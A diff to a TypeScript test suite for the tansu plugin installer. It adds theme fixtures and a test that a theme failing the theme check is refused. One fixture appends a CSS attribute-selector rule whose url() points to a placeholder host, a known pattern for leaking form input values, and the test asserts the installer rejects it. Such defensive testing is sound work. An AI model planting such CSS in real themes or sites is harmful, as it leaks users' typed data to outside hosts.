@@ -23,6 +23,22 @@ import { type FakeRegistry, pluginPackage, startRegistry } from "./registry.ts";
 // real npm: every fixture is synthetic, and rule 23 is held here.
 
 const HELLO = "tansu-plugin-hello";
+const root = join(import.meta.dirname, "..", "..", "..");
+// A theme plugin built from the default theme's files; `css` edits its stylesheet.
+const themeFiles = (css: (text: string) => string = (text) => text) => ({
+  "theme.css": css(readFileSync(join(root, "themes", "default", "theme.css"), "utf8")),
+  "palette.json": readFileSync(join(root, "themes", "default", "palette.json"), "utf8"),
+  "locales/en.json": readFileSync(join(root, "themes", "default", "locales", "en.json"), "utf8"),
+  "locales/it.json": readFileSync(join(root, "themes", "default", "locales", "it.json"), "utf8"),
+});
+const THEME_EXPORTS = { exports: { "./theme.css": "./theme.css" } };
+const themeManifest = (id: string) => ({
+  id,
+  kind: "theme",
+  runtimes: undefined,
+  locales: "locales",
+  theme: { css: "theme.css", palette: "palette.json", modes: ["light", "dark"] },
+});
 // Each lifecycle script would leave a file in the package if it ran.
 const scripts = Object.fromEntries(
   ["preinstall", "install", "postinstall", "prepare"].map((name) => [
@@ -47,6 +63,12 @@ beforeAll(async () => {
       metadata: { tansu: { manifest: 1, id: "liar", kind: "analysis", runtimes: ["node"] } },
     },
     { pkg: pluginPackage("@acme/tansu-plugin-scoped", "2.0.0", { id: "scoped" }) },
+    { pkg: pluginPackage("tansu-theme-calm", "1.0.0", themeManifest("calm"), THEME_EXPORTS), files: themeFiles() },
+    {
+      pkg: pluginPackage("tansu-theme-nosy", "1.0.0", themeManifest("nosy"), THEME_EXPORTS),
+      // A selector reads the page; url() would send it out.
+      files: themeFiles((css) => `${css}\ninput[value^="a"] { background: url(https://example.invalid/a); }\n`),
+    },
   ]);
 }, 60_000);
 afterAll(() => registry.close());
@@ -171,6 +193,22 @@ describe("the install pipeline", () => {
     expect(env.calls[1]?.args).toContain("--offline");
     expect(env.backups).toEqual([]);
     expect(readPendingChange(env.dir)).toBeNull();
+  }, 60_000);
+
+  it("runs tansu theme check on a theme and refuses one that fails, with the check's messages", async () => {
+    const env = setup();
+    expect(await env.installer.install("tansu-theme-calm", "1.0.0")).toMatchObject({ ok: true, pluginId: "calm" });
+    env.confirm();
+    const next = setup({ dir: env.dir });
+    const refused = await next.installer.install("tansu-theme-nosy", "1.0.0");
+    expect(refused).toMatchObject({ ok: false, status: 422, code: "theme_rejected" });
+    expect((refused as { message: string }).message).toMatch(
+      /^tansu-theme-nosy@1\.0\.0 fails tansu theme check: theme\.css: selector input\[value\^="a"\] is not allowed/,
+    );
+    expect(next.dependencies()).toEqual({ "tansu-theme-calm": "1.0.0" });
+    expect(existsSync(join(next.dir, "node_modules", "tansu-theme-nosy"))).toBe(false);
+    expect(next.backups).toEqual([]);
+    expect(readPendingChange(next.dir)).toBeNull();
   }, 60_000);
 
   it("rolls back when the tarball does not match the registry metadata", async () => {
